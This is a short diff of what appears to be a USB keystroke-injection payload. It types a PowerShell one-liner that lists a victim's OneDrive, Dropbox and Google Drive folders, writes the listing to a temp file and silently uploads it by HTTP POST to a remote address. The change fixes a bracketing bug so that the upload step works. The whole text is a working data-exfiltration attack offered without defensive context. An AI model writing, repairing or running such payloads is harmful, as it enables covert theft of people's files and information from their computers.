@@ -16,5 +16,5 @@ STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};Get-ChildItem $env:USERPROFILE
 STRING  -Directory -Force|Where Name -match 'OneDrive|Dropbox|Google Drive'|Get-ChildItem -Recurse
 STRING  -Depth 3 -EA 0|Select FullName,Length,LastWriteTime|Out-File $env:TEMP\od.txt -Encoding
-STRING  utf8;UD $env:TEMP+'\od.txt'"
+STRING  utf8;UD ($env:TEMP+'\od.txt')"
 ENTER
